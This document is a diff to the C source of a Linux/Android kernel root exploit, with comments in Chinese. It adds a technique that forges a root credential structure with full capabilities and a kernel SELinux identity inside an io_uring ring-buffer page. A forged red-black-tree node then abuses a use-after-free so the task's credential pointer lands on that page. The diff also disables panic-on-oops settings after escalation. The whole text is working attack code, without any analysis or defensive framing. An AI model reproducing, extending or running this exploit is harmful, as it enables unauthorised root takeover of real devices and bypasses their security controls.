@@ -29,6 +29,7 @@
 #include <sys/utsname.h>
 #include <sys/wait.h>
 #include <sys/ioctl.h>
+#include <linux/io_uring.h>
 #include <termios.h>
 #include <time.h>
 #include <unistd.h>
@@ -70,6 +71,16 @@ static void log_path(char *buf, size_t sz, const char *name)
 # ifdef __NR_io_destroy
 #  define SYS_io_destroy __NR_io_destroy
 # endif
+#endif
+#ifndef SYS_io_uring_setup
+# ifdef __NR_io_uring_setup
+#  define SYS_io_uring_setup __NR_io_uring_setup
+# else
+#  define SYS_io_uring_setup 425
+# endif
+#endif
+#ifndef IORING_SETUP_CQE32
+#define IORING_SETUP_CQE32 (1U << 11)
 #endif
 /* pty 控制终端 ioctl：bionic/glibc 头文件位置不一，兜底避免编译失败 */
 #ifndef TIOCSCTTY
@@ -571,6 +582,23 @@ static void log_sync(void);
  * 伪造），退出也不会 put 假页；timer 树干净，被 SIGKILL 也不会 rb_next panic。 */
 static char g_pin_pid_file[256];  /* ensure_log_dir() 里填 */
 
+/* io_uring ring buffer 假 cred 页（替代把假 cred 塞进 skb 数据页）：
+ * ring buffer 由 io_pages_map() 分配 order-1 连续页并直接映射到内核线性区，
+ * 用户态 mmap 后可以随时改页内数据；我们把假 cred 放在 ring 元数据之后的
+ * padding 里，task->cred 指向它。ring fd 在 stage_c fork cred_child 之前
+ * 建立，所以 cred_child 及其 settle 子进程天然继承 fd：即使主进程/pin-holder
+ * 退出，页也由 cred_child 自己钉住，不再依赖 worker 的 pin-holder 存活。 */
+static int            g_uring_fd = -1;
+static unsigned char *g_uring_map;
+static size_t         g_uring_map_len;
+static unsigned char *g_uring_cred_user;
+static unsigned         g_uring_cred_off;
+static unsigned         g_uring_blob_off;
+static uint64_t       g_uring_page_kva;
+static uint64_t       g_uring_cred_kva;
+static int            g_uring_ready;
+static int            g_uring_fill_cred(uint64_t node_kva, int during_plant);
+
 /* pin-holder 的存活判据要能被脚本读到：ps 里 "exploit-pin" 与 ps -A 的
  * NAME 截断、以及别的 exploit-* 角色混在一起，grep 容易错判。写一个 pid
  * 文件（.tmp + rename 原子替换），外部 `kill -0 $(cat ...)` 就知道它是死是活。 */
@@ -599,7 +627,7 @@ static void pin_beat(int sig)
 static void hand_off_pins(void)
 {
     pid_t p;
-    if (g_npin <= 0) return;
+    if (g_npin <= 0 && g_uring_fd < 0) return;
     p = fork();
     if (p < 0) {
         LOG_WARN("[pin] pin-holder fork 失败 errno=%d：worker 退出后假页可能回 buddy",
@@ -608,8 +636,9 @@ static void hand_off_pins(void)
     }
     if (p > 0) {
         LOG_INFO("[pin] pin-holder 已在交接中（中间层 pid=%d），"
-                 "%d 对 pin fd 转给脱离会话的常驻进程，活着的 pid 见 %s",
-                 (int)p, g_npin, g_pin_pid_file);
+                 "%d 对 pin fd%s 转给脱离会话的常驻进程，活着的 pid 见 %s",
+                 (int)p, g_npin, g_uring_fd >= 0 ? " + io_uring fd" : "",
+                 g_pin_pid_file);
         return;
     }
     /* 二次 fork：让 pin-holder 的父直接是 init。worker 随后退出时不再有任何
@@ -4465,6 +4494,222 @@ out:
     return -1;
 }
 
+/* ==========================================================================
+ * [3.5] io_uring ring buffer 假 cred 页
+ *
+ * 视频方案的核心：io_uring_setup() 会用 io_pages_map() 分配一块 order 页，
+ * 并把 io_rings 元数据放在页首；用户态 mmap(IORING_OFF_SQ_RING) 映射的是
+ * 同一块物理页，且内核只使用元数据到 sq_array 末尾（used）为止，后面的
+ * padding 不属于任何 ring 字段。把假 cred 放进 padding，用户态随时可改，
+ * 内核只通过 task->cred 读它。
+ *
+ * 这里选 entries=64 + IORING_SETUP_CQE32 是为了让 ring 和 sqes 的分配阶数
+ * 不同：CQE32 下 rings 大小 = ALIGN((64 + 128*16)*2, 64) + 64*4 = 4480B
+ * -> order=1（8KB，__GFP_ACCOUNT），而 sqes = 64*64 = 4096B -> order=0。
+ * 所以短窗口里本 pid 唯一的一条 order=1 + ACCOUNT 的 mm_page_alloc 就是
+ * rings 页，PFN 不会和 sqes 混淆。
+ *
+ * 生命周期：ring fd 在 stage_c fork cred_child 之前创建，cred_child 以及
+ * settle 子进程都继承它；即使主进程和 pin-holder 都退出，cred_child 仍然
+ * 持有 ring 的 file 引用，页不会回 buddy（这一点比 skb 方案只靠 pin-holder
+ * 钉页更稳）。
+ * ========================================================================== */
+static int g_uring_fill_cred(uint64_t node_kva, int during_plant)
+{
+    unsigned char *c, *blob;
+    uint64_t *q;
+
+    if (!g_uring_ready || !g_uring_map || !g_uring_cred_user)
+        return -1;
+    if (g_uring_blob_off + 32 > g_uring_map_len ||
+        g_uring_cred_off + P.cred_size > g_uring_map_len)
+        return -1;
+    /* 偏移表里 cred 字段必须在 cred_size 内，否则写越界会污染页尾或
+     * 别的映射；失败时由调用方回退到 skb 页方案。 */
+    if ((size_t)P.cred_off_security + 8 > P.cred_size ||
+        (size_t)P.cred_off_user + 8 > P.cred_size ||
+        (size_t)P.cred_off_user_ns + 8 > P.cred_size ||
+        (size_t)P.cred_off_ucounts + 8 > P.cred_size ||
+        (size_t)P.cred_off_groups + 8 > P.cred_size ||
+        (size_t)P.cred_cap_amb + 8 > P.cred_size)
+        return -1;
+
+    c = g_uring_cred_user;
+    blob = (unsigned char *)g_uring_map + g_uring_blob_off;
+    memset(c, 0, P.cred_size);
+    memset(blob, 0, 32);
+
+    q = (uint64_t *)c;
+    q[0] = 0;                                  /* usage = 0 */
+    /* rb_erase_augmented 走完前，+8 是假 rb_node 的 rb_right，必须等于
+     * 当前 victim 的 node_kva，rb_next 才会在第一步比较就成立、爬到
+     * cred_kva 后因 cred[0]==0 返回 NULL，leftmost 被清空，cleanup 收工。
+     * 但 __rb_change_child() 随后会把 &task->cred 写进 cred+8；UAF 返回后
+     * 用 during_plant=0 再调一次本函数，把 cred+8..+16 的垃圾清掉。 */
+    q[1] = during_plant ? node_kva : 0;
+    q[2] = 0;
+
+    *(uint64_t *)(c + P.cred_cap_inh)  = 0;
+    *(uint64_t *)(c + P.cred_cap_perm) = g_cap_mask;
+    *(uint64_t *)(c + P.cred_cap_eff)  = g_cap_mask;
+    *(uint64_t *)(c + P.cred_cap_bset) = g_cap_mask;
+    *(uint64_t *)(c + P.cred_cap_amb)  = 0;
+    *(uint64_t *)(c + P.cred_off_security) = g_uring_page_kva + g_uring_blob_off;
+    *(uint32_t *)(blob + 0x00) = 1;            /* tsec->osid = SECINITSID_KERNEL */
+    *(uint32_t *)(blob + 0x04) = 1;            /* tsec->sid  = SECINITSID_KERNEL */
+    *(uint64_t *)(c + P.cred_off_user)     = slide_addr(P.root_user);
+    *(uint64_t *)(c + P.cred_off_user_ns)  = slide_addr(P.user_ns);
+    *(uint64_t *)(c + P.cred_off_ucounts)  = slide_addr(P.ucounts);
+    *(uint64_t *)(c + P.cred_off_groups)   = slide_addr(P.groups);
+
+    if (during_plant) {
+        STAGE_LOG_V1("io_uring cred 填充：cred=%#" PRIx64 " node=%#" PRIx64
+                     " caps perm=%#" PRIx64 " eff=%#" PRIx64 " bset=%#" PRIx64
+                     " security=%#" PRIx64,
+                     g_uring_cred_kva, node_kva,
+                     *(uint64_t *)(c + P.cred_cap_perm),
+                     *(uint64_t *)(c + P.cred_cap_eff),
+                     *(uint64_t *)(c + P.cred_cap_bset),
+                     *(uint64_t *)(c + P.cred_off_security));
+    }
+    return 0;
+}
+
+static int io_uring_prepare_cred(void)
+{
+    struct io_uring_params p;
+    unsigned char *m = MAP_FAILED;
+    size_t map_len = 0, used;
+    uint64_t pfn = 0;
+    int fd = -1, found = 0, err = 0;
+    int ncpu, c;
+    unsigned cred_off, blob_off;
+
+    if (g_uring_ready) return 0;
+    memset(&p, 0, sizeof(p));
+    p.flags = IORING_SETUP_CQE32;
+
+    /* 先清 trace，确保下面捕获到的只有 io_uring_setup 自己的分配。 */
+    write_file(TRACE "/tracing_on", "0\n");
+    disarm_all();
+    (void)set_buffer_kb(256);
+    if (arm_kmem_event("mm_page_alloc")) {
+        STAGE_LOG("io_uring: 无法启用 mm_page_alloc trace，回退 skb 假 cred 页");
+        goto fail;
+    }
+    if (trace_off_on()) {
+        STAGE_LOG("io_uring: trace_off_on 失败，回退 skb 假 cred 页");
+        goto fail;
+    }
+    (void)pin_cpu(0);
+    fd = (int)syscall(SYS_io_uring_setup, 64u, &p);
+    err = errno;
+    write_file(TRACE "/tracing_on", "0\n");
+    if (fd < 0) {
+        STAGE_LOG("io_uring_setup(64, CQE32) 失败 errno=%d (%s)，回退 skb 假 cred 页",
+                  err, strerror(err));
+        goto fail;
+    }
+
+    ncpu = cpu_count();
+    for (c = 0; c < ncpu; c++) {
+        char path[128], line[768];
+        FILE *f;
+        snprintf(path, sizeof(path), TRACE "/per_cpu/cpu%d/trace", c);
+        f = fopen(path, "r");
+        if (!f) continue;
+        while (fgets(line, sizeof(line), f)) {
+            int who, ord, acct;
+            uint64_t pp;
+            if (!strstr(line, "mm_page_alloc:")) continue;
+            who = parse_comm_pid(line);
+            if (who != (int)getpid()) continue;
+            ord = parse_order(line);
+            acct = parse_gfp_account(line);
+            pp = parse_pfn(line);
+            LOG_V1("[uring] trace cpu=%d ord=%d acct=%d pfn=%#" PRIx64,
+                   c, ord, acct, pp);
+            if (ord == 1 && acct != 0 && pp != UINT64_MAX && pp != 0) {
+                if (!found) pfn = pp;
+                found++;
+            }
+        }
+        fclose(f);
+    }
+    if (found != 1 || !pfn) {
+        STAGE_LOG("io_uring: ring PFN 捕获异常 found=%d pfn=%#" PRIx64
+                  "（要求唯一 order=1+ACCOUNT），回退 skb 假 cred 页",
+                  found, pfn);
+        goto fail;
+    }
+
+    used = (size_t)p.sq_off.array + (size_t)p.sq_entries * sizeof(uint32_t);
+    if (p.sq_entries != 64 || p.cq_entries != 128 || used == 0 || used > 8192) {
+        STAGE_LOG("io_uring: 参数异常 sq=%u cq=%u sq_array@%u used=%zu",
+                  p.sq_entries, p.cq_entries, p.sq_off.array, used);
+        goto fail;
+    }
+    map_len = ((used + 4095u) / 4096u) * 4096u;
+    m = mmap(NULL, map_len, PROT_READ | PROT_WRITE, MAP_SHARED, fd,
+             IORING_OFF_SQ_RING);
+    if (m == MAP_FAILED) {
+        STAGE_LOG("io_uring: mmap ring 失败 errno=%d (%s)", errno, strerror(errno));
+        goto fail;
+    }
+    if ((size_t)p.sq_off.ring_entries + 4 > map_len ||
+        (size_t)p.cq_off.ring_entries + 4 > map_len ||
+        *(uint32_t *)(m + p.sq_off.ring_entries) != p.sq_entries ||
+        *(uint32_t *)(m + p.cq_off.ring_entries) != p.cq_entries) {
+        STAGE_LOG("io_uring: mmap 内容校验失败（ring_entries/mask 对不上）");
+        goto fail;
+    }
+
+    cred_off = (unsigned)((used + 63u) & ~(size_t)63u);
+    if ((size_t)cred_off + P.cred_size > map_len) {
+        STAGE_LOG("io_uring: padding 不够放 cred（used=%zu cred_off=%u size=%u len=%zu）",
+                  used, cred_off, P.cred_size, map_len);
+        goto fail;
+    }
+    blob_off = (unsigned)(((size_t)cred_off + P.cred_size + 7u) & ~(size_t)7u);
+    if ((size_t)blob_off + 32 > map_len) {
+        STAGE_LOG("io_uring: padding 不够放 SELinux blob（blob_off=%u len=%zu）",
+                  blob_off, map_len);
+        goto fail;
+    }
+    /* 只清 padding，绝不能 memset 页首的 io_rings 元数据。 */
+    memset(m + cred_off, 0, map_len - cred_off);
+
+    g_uring_fd = fd;
+    g_uring_map = m;
+    g_uring_map_len = map_len;
+    g_uring_cred_off = cred_off;
+    g_uring_blob_off = blob_off;
+    g_uring_cred_user = m + cred_off;
+    g_uring_page_kva = P.page_offset + (pfn << 12);
+    g_uring_cred_kva = g_uring_page_kva + cred_off;
+    g_uring_ready = 1;
+    if (g_uring_fill_cred(0, 0)) {
+        g_uring_ready = 0;
+        g_uring_fd = -1;
+        g_uring_map = NULL;
+        g_uring_cred_user = NULL;
+        STAGE_LOG("io_uring: 假 cred 字段填充失败（偏移表越界），回退 skb 假 cred 页");
+        goto fail;
+    }
+    STAGE_LOG("io_uring 假 cred 页就绪：fd=%d pfn=%#" PRIx64 " map=%p len=%zu"
+              " used=%zu cred_off=%#x blob_off=%#x cred_kva=%#" PRIx64,
+              fd, pfn, (void *)m, map_len, used, cred_off, blob_off,
+              g_uring_cred_kva);
+    disarm_all();
+    return 0;
+
+fail:
+    if (m != MAP_FAILED) munmap(m, map_len);
+    if (fd >= 0) close(fd);
+    disarm_all();
+    return -1;
+}
+
 static int task_size_in_window(uint64_t v)
 {
     if (!P.task_struct_size) return 0;
@@ -4482,6 +4727,13 @@ static int stage_c_leak_task(void)
     if (!buf) return -1;
 
     if (pipe(g_wake) || pipe(g_report)) return -1;
+
+    /* 必须在 fork cred_child 之前建立 io_uring ring：cred_child（以及后来
+     * settle 出来的命令循环子进程）会继承 ring fd 与共享映射，由它自己钉住
+     * 假 cred 所在的物理页，而不是依赖 worker 退出前的 pin-holder。
+     * 建立失败（例如 shell seccomp 禁了 io_uring_setup）不影响后续流程：
+     * stage_e 会检测 g_uring_ready 并回退到原来的 skb 页假 cred 路径。 */
+    (void)io_uring_prepare_cred();
 
     /* 对齐校准 A/B 的启用仪式。在「直接写 enable 被拒、必须走 rss_stat
      * trigger 回退」的 ROM 上，enable_event 规则要等 rss_stat 命中才真正把
@@ -4844,6 +5096,25 @@ static int build_stream_pattern(unsigned char *pat, unsigned node_off,
                                 uint64_t base, uint64_t target, uint64_t victim)
 {
     if (g_plant_cred) {
+        if (g_uring_ready) {
+            /* 假 cred 已放在 io_uring ring 页的 padding 里，这一轮 skb 页
+             * 只负责承载伪造 rb_node；cred_kva 不再由 skb 页推导。 */
+            uint64_t node_kva = victim + P.kitimer_node;
+            uint64_t *rbn = (uint64_t *)(pat + node_off);
+
+            if (g_uring_fill_cred(node_kva, 1)) {
+                STAGE_LOG("io_uring 假 cred 填充失败（偏移表越界）");
+                return -1;
+            }
+            rbn[0] = g_uring_cred_kva;         /* 写入 task->cred 的值 */
+            rbn[1] = 0;                        /* rb_right=0 -> left-child 分支 */
+            rbn[2] = g_task + P.task_cred;     /* rb_left = &task->cred */
+            g_cred_kva = g_uring_cred_kva;
+            STAGE_LOG("io_uring rb_node=%#" PRIx64 " cred=%#" PRIx64
+                      " task+cred=%#" PRIx64,
+                      node_kva, g_uring_cred_kva, g_task + P.task_cred);
+            return 0;
+        }
         /*
          * 伪造整页 cred 形态。
          *
@@ -6013,6 +6284,9 @@ static int stage_e_escalate_cred(void)
     int rooted = 0;
     uint64_t caps = 0;
     int e3_blocked = 0;
+    int uring_e3 = g_uring_ready;
+    if (uring_e3)
+        STAGE_LOG("E3 使用 io_uring ring 页假 cred（E1/E2 省掉，不再先清 uid）");
 
     /* 进 E3 前复核一次 SELinux：stage_d 的 12 轮可能只是「没确认」，
      * 不是「已关」。enforcing 下 selinux_capget/selinux_capset 会拿 blob
@@ -6047,6 +6321,7 @@ static int stage_e_escalate_cred(void)
      * 再让这个 uid=0 的子进程把 panic_on_oops 关掉兜底。
      */
 
+    if (!uring_e3) {
     /* [E1] 写 0 清 cred_child 的 uid/euid/fsuid：只改 cred 结构体，
      * 不换 task->cred 指针。
      *
@@ -6125,6 +6400,14 @@ static int stage_e_escalate_cred(void)
     if (!g_panic_defused)
         STAGE_LOG("警告：panic_on_oops 仍未确认关闭；本机 CONFIG_PANIC_ON_OOPS=y，"
                   "E3 的第一次 oops 就会整机 panic（且这只覆盖进程上下文的 die）");
+    } else {
+        /* io_uring 假 cred 本身就是 uid=0 + FULLCAP：不需要先做三次写 0
+         * 拿残血 root，也不需要 E2 让子进程代写 sysctl（panic_on_oops 已在
+         * main 的 defuse_panic 尝试过；没成功的话 settle 后由正规 cred 子
+         * 进程补写）。整个提权只剩下一轮 E3 写原语。 */
+        caps = 0;
+        STAGE_LOG("跳过 E1/E2：等待 E3 一次性换成 io_uring 里的 uid=0+FULLCAP cred");
+    }
 
     /* [E3] 伪造整页 cred，把 cap_effective 补满
      *
@@ -6139,6 +6422,13 @@ static int stage_e_escalate_cred(void)
      *   页重新拉进 UAF 窗口，实测补刀后 bset 1→0、uid 变成内核地址高位，
      *   四轮全白跑。垃圾身份交给 settle 的 setresgid/setresuid 校正。 */
     if (!caps && e3_blocked) {
+        if (uring_e3) {
+            STAGE_LOG("E3 跳过（SELinux 未确认 Permissive）：io_uring 路径没有执行 "
+                      "E1/E2，cred_child 仍是普通 shell（uid=2000，无 cap），"
+                      "直接按失败返回；加 --force-e3 可强行进入 E3");
+            log_sync();
+            return -1;
+        }
         STAGE_LOG("E3 跳过：SELinux 未确认 Permissive。继续跑只会白烧 4 轮 "
                   "plant（每轮留一个悬垂僵尸，8 个僵尸后 finish() "
                   "永久 pause），而且 task->cred 会被改成验证不了的页。"
@@ -6155,8 +6445,19 @@ static int stage_e_escalate_cred(void)
             int pb = 0, pr = -1;
             STAGE_LOG("E3 第 %d/4 轮：获取CAP", attempt);
             g_cred_kva = 0;
+            if (uring_e3) {
+                /* 上一轮若只是 UAF miss，ring 页仍是我们独占的；把 +8 的
+                 * node_kva 和临时垃圾清掉，下一轮 build_stream_pattern
+                 * 会按新 victim 重新写入 node_kva。 */
+                if (g_uring_fill_cred(0, 0)) {
+                    STAGE_LOG("io_uring 假 cred 重置失败，中止 E3");
+                    break;
+                }
+            }
             g_plant_cred = 1;
-            g_pin_want = 1;              /* 装上去的页必须留在 skb 里 */
+            /* skb 方案要把承载假 cred 的 skb 页钉住；io_uring 方案的页由
+             * ring fd 钉住（cred_child 在 stage_c 就继承了），不用 pin skb。 */
+            g_pin_want = uring_e3 ? 0 : 1;
             if (one_uaf(0)) {
                 g_pin_want = 0;
                 g_plant_cred = 0;
@@ -6167,6 +6468,17 @@ static int stage_e_escalate_cred(void)
             g_fake_cred = 1;             /* cred_child->cred 已指向伪造页 */
             ck = g_cred_kva;
             if (!ck) { STAGE_LOG("页内 cred 地址未生成，重试"); continue; }
+            if (uring_e3) {
+                /* rb_erase 已完成：__rb_change_child() 把 &task->cred 写进了
+                 * 假 cred 的 +8（gid/suid），这里直接用 mmap 地址把整份假
+                 * cred 重写干净。skb 方案做不到这一点，只能靠 settle 的
+                 * setresgid/setresuid 事后校正；现在不需要第二次 UAF。 */
+                if (g_uring_fill_cred(0, 0)) {
+                    STAGE_LOG("io_uring 假 cred 事后修复失败");
+                    break;
+                }
+                STAGE_LOG_V1("io_uring 假 cred 已修复（cred+8 清零，caps/uid/security 重写）");
+            }
             STAGE_LOG_V1("task=%#" PRIx64 " -> cred=%#" PRIx64
                          "（uid@%u euid@%u caps@%u）",
                          g_task, ck, P.cred_uid, P.cred_uid + 0x10,
@@ -6276,6 +6588,24 @@ static int stage_e_escalate_cred(void)
         }
         g_plant_cred = 0;
         g_pin_want = 0;
+    }
+
+    /* E1/E2 在 io_uring 路径被跳过，panic 相关的 sysctl 改由 settle 后的
+     * 正规 uid=0 cred_child 补写（此时它已拿到 CAP_SYS_MODULE，写入不会
+     * 像主进程那样 EACCES）。 */
+    if (uring_e3 && g_caps_ok &&
+        (!g_panic_defused || (g_panic_timeout > 0 && !g_panic_timeout_ok))) {
+        int rb_panic = -1, rb_pt = -1;
+        int src = cred_child_sysctl(&rb_panic, &rb_pt);
+        if (src < 0) {
+            STAGE_LOG("settle 后补写 sysctl 失败（cred_child 无应答）");
+        } else {
+            if (rb_panic == 0) g_panic_defused = 1;
+            if (g_panic_timeout > 0 && rb_pt == g_panic_timeout)
+                g_panic_timeout_ok = 1;
+            STAGE_LOG("settle 后补写 sysctl：rc=%d panic_on_oops=%d panic=%d",
+                      src, rb_panic, rb_pt);
+        }
     }
 
     /* 这里以前还有一次 stage_expose_kallsyms()，理由是「E3 拿到 CAP_SYSLOG
